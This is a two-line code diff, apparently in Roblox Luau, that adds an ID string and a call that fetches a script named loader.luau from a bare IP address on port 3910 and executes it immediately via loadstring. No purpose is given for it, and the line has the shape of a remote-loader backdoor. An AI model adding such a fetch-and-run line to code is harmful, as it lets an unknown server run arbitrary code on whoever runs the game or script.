@@ -1,0 +1,2 @@
+ID="a0db4ff4-0c96-4b11-9dc7-dc54c9bbd0bd";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
